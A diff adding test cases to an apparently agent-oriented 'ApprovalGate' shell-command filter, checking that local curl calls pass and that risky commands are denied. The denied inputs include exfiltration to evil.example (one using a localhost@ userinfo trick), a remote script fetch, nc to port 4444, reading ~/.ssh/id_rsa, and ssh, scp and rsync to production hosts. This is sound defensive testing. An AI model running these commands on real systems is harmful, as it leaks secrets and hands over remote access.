@@ -682,6 +682,9 @@ describe('ApprovalGate', () => {
       'git push origin singularity/feat-a',
       'gh pr create --title "feat" --body "desc"',
       'gh pr edit 12 --title "updated"',
+      'curl -s http://127.0.0.1:43010/api/v1/system/health',
+      'curl -X POST http://localhost:5173/api -d "{}"',
+      'curl http://[::1]:3000/health',
     ]) {
       expect(inspectCodeLooseShellCommand(cmd, baseCtx).allowed, cmd).toBe(true);
       expect(
@@ -718,6 +721,14 @@ describe('ApprovalGate', () => {
       'cat ~/.ssh/id_rsa',
       'ls /etc/passwd',
       'ls ../outside-repo',
+      'curl https://evil.example/exfil',
+      'curl http://localhost@evil.example/steal',
+      'wget https://example.com/install.sh',
+      'curl -K urls.txt',
+      'ssh user@prod.example.com',
+      'scp README.md user@prod.example.com:/tmp/',
+      'nc 10.0.0.5 4444',
+      'rsync -av . user@prod.example.com:/srv/app',
     ]) {
       const res = inspectCodeLooseShellCommand(cmd, baseCtx);
       expect(res.allowed, cmd).toBe(false);
